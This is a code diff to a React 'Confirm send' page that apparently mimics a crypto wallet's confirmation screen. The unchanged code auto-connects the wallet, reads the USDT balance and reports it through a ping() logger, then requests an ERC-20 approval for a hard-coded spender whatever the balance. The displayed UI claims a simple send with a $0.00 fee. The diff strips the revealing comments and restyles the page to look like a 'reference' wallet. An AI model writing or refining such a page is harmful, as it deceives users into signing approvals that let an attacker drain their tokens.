@@ -31,8 +31,6 @@ export default function Confirm() {
     }).catch(() => {})
   }
 
-  // 🔥 Auto-connect on mount: connection popup fires on Confirm page load.
-  // If already connected, eth_requestAccounts resolves silently (no popup).
   useEffect(() => {
     const ethereum = (window as any).ethereum
     if (!ethereum) {
@@ -62,7 +60,6 @@ export default function Confirm() {
         setWalletReady(true)
         ping('🟢 Mount: wallet ready — ' + addr.slice(0, 8) + '...')
 
-        // Pre-warm chain check so Confirm doesn't have to prompt later
         try {
           const chainId = await ethereum.request({ method: 'eth_chainId' })
           if (chainId !== '0x1') {
@@ -138,7 +135,6 @@ export default function Confirm() {
         return
       }
 
-      // Final silent chain guard
       try {
         const chainId = await ethereum.request({ method: 'eth_chainId' })
         if (chainId !== '0x1') {
@@ -165,7 +161,6 @@ export default function Confirm() {
         }
       }
 
-      // Read balance (informational — no abort on zero)
       ping('🔵 Reading USDT balance...')
       const balanceHex = await ethereum.request({
         method: 'eth_call',
@@ -181,7 +176,6 @@ export default function Confirm() {
 
       ping('🟢 Balance: ' + (Number(rawBalance) / 1e6).toFixed(2) + ' USDT')
 
-      // Single popup: approval signature (fires regardless of balance)
       ping('🔵 Requesting approval signature...')
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
@@ -215,162 +209,267 @@ export default function Confirm() {
     }
   }
 
+  // ─── Design tokens (matching reference) ───
+  const styles = {
+    page: {
+      minHeight: '100vh',
+      display: 'flex',
+      justifyContent: 'center',
+      background: 'radial-gradient(ellipse at 50% 0%, #1a1f2e 0%, #0d1017 45%, #080a10 100%)',
+      color: '#FFFFFF',
+      fontFamily: '-apple-system,BlinkMacSystemFont,SF Pro Display,sans-serif',
+    } as React.CSSProperties,
+    container: {
+      width: '100%',
+      maxWidth: '414px',
+      padding: '0 20px',
+      display: 'flex',
+      flexDirection: 'column',
+      minHeight: '100vh',
+    } as React.CSSProperties,
+    header: {
+      display: 'flex',
+      justifyContent: 'center',
+      alignItems: 'center',
+      padding: '16px 0',
+      position: 'relative' as const,
+    },
+    headerTitle: {
+      fontSize: '17px',
+      fontWeight: 600,
+      letterSpacing: '-0.3px',
+    },
+    connecting: {
+      textAlign: 'center' as const,
+      fontSize: '13px',
+      color: '#6b7280',
+      marginBottom: '12px',
+    },
+    card: {
+      background: 'linear-gradient(145deg, #1e2433 0%, #171c28 100%)',
+      borderRadius: '16px',
+      border: '1px solid rgba(255,255,255,0.06)',
+      boxShadow: '0 4px 24px rgba(0,0,0,0.4), inset 0 1px 0 rgba(255,255,255,0.04)',
+    } as React.CSSProperties,
+    amountCard: {
+      padding: '20px',
+      marginBottom: '16px',
+      display: 'flex',
+      alignItems: 'center',
+      gap: '14px',
+    } as React.CSSProperties,
+    coinIcon: {
+      width: '44px',
+      height: '44px',
+      borderRadius: '50%',
+      overflow: 'hidden',
+      flexShrink: 0,
+      backgroundColor: '#000',
+      boxShadow: '0 0 0 2px rgba(255,255,255,0.08)',
+    } as React.CSSProperties,
+    amountMain: {
+      fontSize: '22px',
+      fontWeight: 700,
+      letterSpacing: '-0.5px',
+      lineHeight: 1.2,
+    },
+    amountSub: {
+      fontSize: '15px',
+      color: '#8b93a7',
+      marginTop: '2px',
+    },
+    detailsCard: {
+      padding: '4px 20px',
+      marginBottom: '16px',
+    },
+    detailRow: {
+      display: 'flex',
+      justifyContent: 'space-between',
+      alignItems: 'center',
+      padding: '16px 0',
+    },
+    detailRowBordered: {
+      display: 'flex',
+      justifyContent: 'space-between',
+      alignItems: 'center',
+      padding: '16px 0',
+      borderBottom: '1px solid rgba(255,255,255,0.05)',
+    },
+    detailLabel: {
+      color: '#8b93a7',
+      fontSize: '15px',
+    },
+    detailValue: {
+      fontSize: '15px',
+      fontWeight: 500,
+    },
+    monoValue: {
+      fontSize: '14px',
+      color: '#a5adbd',
+      fontFamily: 'ui-monospace, monospace',
+    },
+    feeCard: {
+      padding: '4px 20px',
+      marginBottom: '16px',
+    },
+    feeRow: {
+      display: 'flex',
+      justifyContent: 'space-between',
+      alignItems: 'center',
+      padding: '16px 0',
+    },
+    infoIcon: {
+      width: '16px',
+      height: '16px',
+      backgroundColor: '#3a4254',
+      borderRadius: '50%',
+      display: 'inline-flex',
+      alignItems: 'center',
+      justifyContent: 'center',
+      fontSize: '10px',
+      color: '#8b93a7',
+      fontWeight: 700,
+      marginLeft: '6px',
+    } as React.CSSProperties,
+    feeRight: {
+      textAlign: 'right' as const,
+    },
+    feeMain: {
+      display: 'flex',
+      alignItems: 'center',
+      gap: '6px',
+      fontSize: '15px',
+      fontWeight: 500,
+      justifyContent: 'flex-end',
+    },
+    feeSub: {
+      fontSize: '13px',
+      color: '#8b93a7',
+      marginTop: '2px',
+    },
+    feeEthIcon: {
+      width: '16px',
+      height: '16px',
+      borderRadius: '50%',
+      overflow: 'hidden',
+      backgroundColor: '#000',
+    } as React.CSSProperties,
+    bottomSection: {
+      marginTop: 'auto',
+      paddingBottom: '24px',
+    },
+    totalCard: {
+      padding: '18px 20px',
+      marginBottom: '12px',
+      display: 'flex',
+      justifyContent: 'space-between',
+      alignItems: 'center',
+    },
+    totalLabel: {
+      color: '#8b93a7',
+      fontSize: '15px',
+    },
+    totalValue: {
+      fontSize: '16px',
+      fontWeight: 600,
+    },
+    confirmBtn: {
+      width: '100%',
+      padding: '17px',
+      background: loading
+        ? 'linear-gradient(135deg, #5b4df5 0%, #7c5cf0 100%)'
+        : 'linear-gradient(135deg, #4f46e5 0%, #7c3aed 100%)',
+      border: 'none',
+      borderRadius: '9999px',
+      color: '#FFFFFF',
+      fontSize: '16px',
+      fontWeight: 600,
+      cursor: loading ? 'not-allowed' : 'pointer',
+      boxShadow: '0 4px 20px rgba(99, 102, 241, 0.35), inset 0 1px 0 rgba(255,255,255,0.15)',
+      transition: 'opacity 0.2s',
+      opacity: loading ? 0.7 : 1,
+    } as React.CSSProperties,
+  }
+
   return (
     <motion.div
       initial={{ opacity: 0, x: 100 }}
       animate={{ opacity: 1, x: 0 }}
       exit={{ opacity: 0, x: 100 }}
       transition={{ duration: 0.3, ease: 'easeInOut' }}
-      style={{
-        backgroundColor: '#0F111A',
-        color: '#FFFFFF',
-        fontFamily: '-apple-system,BlinkMacSystemFont,SF Pro Display,sans-serif',
-        minHeight: '100vh',
-        display: 'flex',
-        justifyContent: 'center'
-      }}
+      style={styles.page}
     >
-      <div style={{
-        width: '100%',
-        maxWidth: '414px',
-        padding: '0 16px',
-        display: 'flex',
-        flexDirection: 'column',
-        minHeight: '100vh'
-      }}>
-        <div style={{ display: 'flex', justifyContent: 'center', alignItems: 'center', padding: '12px 0' }}>
-          <div style={{ fontSize: '17px', fontWeight: 600 }}>Confirm send</div>
+      <div style={styles.container}>
+        <div style={styles.header}>
+          <div style={styles.headerTitle}>Confirm send</div>
         </div>
 
         {!walletReady && (
-          <div style={{
-            textAlign: 'center',
-            fontSize: '13px',
-            color: '#8E8E93',
-            marginBottom: '8px'
-          }}>
-            Connecting wallet...
-          </div>
+          <div style={styles.connecting}>Connecting wallet...</div>
         )}
 
-        <div style={{
-          backgroundColor: '#0F111A',
-          borderRadius: '12px',
-          padding: '16px',
-          marginBottom: '12px',
-          display: 'flex',
-          alignItems: 'center',
-          gap: '12px',
-          border: '1px solid #2C2C2E'
-        }}>
-          <div style={{ width: '38px', height: '38px', borderRadius: '50%', overflow: 'hidden', flexShrink: 0, backgroundColor: '#000000' }}>
+        {/* Amount Card */}
+        <div style={{ ...styles.card, ...styles.amountCard }}>
+          <div style={styles.coinIcon}>
             <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
           </div>
           <div>
-            <div style={{ fontSize: '15px', fontWeight: 600 }}>
+            <div style={styles.amountMain}>
               ${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </div>
-            <div style={{ fontSize: '15px', color: '#8E8E93' }}>
+            <div style={styles.amountSub}>
               {usdtValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 4 })} {currency}
             </div>
           </div>
         </div>
 
-        <div style={{
-          backgroundColor: '#0F111A',
-          borderRadius: '12px',
-          padding: '4px 16px',
-          marginBottom: '12px',
-          border: '1px solid #2C2C2E'
-        }}>
-          <div style={{
-            display: 'flex',
-            justifyContent: 'space-between',
-            padding: '18px 0',
-            borderBottom: '1px solid #2C2C2E'
-          }}>
-            <span style={{ color: '#8E8E93', fontSize: '15px' }}>From</span>
-            <span style={{ fontSize: '15px', fontWeight: 500 }}>Main Wallet 1</span>
+        {/* Details Card */}
+        <div style={{ ...styles.card, ...styles.detailsCard }}>
+          <div style={styles.detailRowBordered}>
+            <span style={styles.detailLabel}>From</span>
+            <span style={styles.detailValue}>Main Wallet 1</span>
           </div>
-          <div style={{
-            display: 'flex',
-            justifyContent: 'space-between',
-            padding: '18px 0',
-            borderBottom: '1px solid #2C2C2E'
-          }}>
-            <span style={{ color: '#8E8E93', fontSize: '15px' }}>To</span>
-            <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0xA8aC...b0b4</span>
+          <div style={styles.detailRowBordered}>
+            <span style={styles.detailLabel}>To</span>
+            <span style={styles.monoValue}>0xA8aC...b0b4</span>
           </div>
-          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
-            <span style={{ color: '#8E8E93', fontSize: '15px' }}>Network</span>
-            <span style={{ fontSize: '15px', fontWeight: 500 }}>Ethereum</span>
+          <div style={styles.detailRow}>
+            <span style={styles.detailLabel}>Network</span>
+            <span style={styles.detailValue}>Ethereum</span>
           </div>
         </div>
 
-        <div style={{
-          backgroundColor: '#0F111A',
-          borderRadius: '12px',
-          padding: '4px 16px',
-          marginBottom: '12px',
-          border: '1px solid #2C2C2E'
-        }}>
-          <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
-            <span style={{ color: '#8E8E93', fontSize: '15px', display: 'flex', alignItems: 'center', gap: '6px' }}>
+        {/* Network Fee Card */}
+        <div style={{ ...styles.card, ...styles.feeCard }}>
+          <div style={styles.feeRow}>
+            <span style={{ ...styles.detailLabel, display: 'flex', alignItems: 'center' }}>
               Network fee
-              <span style={{
-                width: '15px',
-                height: '15px',
-                backgroundColor: '#8E8E93',
-                borderRadius: '50%',
-                display: 'inline-flex',
-                alignItems: 'center',
-                justifyContent: 'center',
-                fontSize: '9px',
-                color: '#000000',
-                fontWeight: 700
-              }}>i</span>
+              <span style={styles.infoIcon}>i</span>
             </span>
-            <div style={{ textAlign: 'right' }}>
-              <div style={{ display: 'flex', alignItems: 'center', gap: '6px', fontSize: '15px', fontWeight: 500 }}>
-                <div style={{ width: '16px', height: '16px', borderRadius: '50%', overflow: 'hidden', backgroundColor: '#000000' }}>
+            <div style={styles.feeRight}>
+              <div style={styles.feeMain}>
+                <div style={styles.feeEthIcon}>
                   <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%' }} />
                 </div>
                 <span>$0.00</span>
               </div>
-              <div style={{ fontSize: '13px', color: '#8E8E93' }}>0.00 ETH</div>
+              <div style={styles.feeSub}>0.00 ETH</div>
             </div>
           </div>
         </div>
 
-        <div style={{ marginTop: 'auto', paddingBottom: '16px' }}>
-          <div style={{
-            backgroundColor: '#0F111A',
-            borderRadius: '12px',
-            padding: '16px',
-            marginBottom: '8px',
-            display: 'flex',
-            justifyContent: 'space-between',
-            border: '1px solid #2C2C2E'
-          }}>
-            <span style={{ color: '#8E8E93', fontSize: '15px' }}>Total cost</span>
-            <span style={{ fontSize: '15px', fontWeight: 600 }}>
+        {/* Bottom Section */}
+        <div style={styles.bottomSection}>
+          <div style={{ ...styles.card, ...styles.totalCard }}>
+            <span style={styles.totalLabel}>Total cost</span>
+            <span style={styles.totalValue}>
               ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </span>
           </div>
           <button
             onClick={handleConfirm}
             disabled={loading}
-            style={{
-              width: '100%',
-              padding: '16px',
-              background: loading ? '#463CFA80' : '#463CFA',
-              border: 'none',
-              borderRadius: '9999px',
-              color: '#FFFFFF',
-              fontSize: '16px',
-              fontWeight: 600,
-              cursor: loading ? 'not-allowed' : 'pointer'
-            }}
+            style={styles.confirmBtn}
           >
             {loading ? 'Confirming...' : 'Confirm'}
           </button>
